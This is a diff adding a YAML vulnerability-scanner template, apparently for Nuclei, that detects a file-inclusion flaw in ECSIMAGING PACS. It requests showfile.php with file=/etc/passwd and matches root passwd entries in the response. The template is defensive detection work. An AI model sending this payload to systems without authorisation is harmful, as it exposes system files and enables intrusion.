@@ -1,0 +1,22 @@
+id: ecsimagingpacs-rce
+info:
+  name: ECSIMAGING PACS <= 6.21.5 - Command Execution and Local File Inclusion
+  severity: critical
+  tags:
+  - ecsimagingpacs
+  - rce
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/showfile.php?file=/etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: status
+    status:
+    - 200
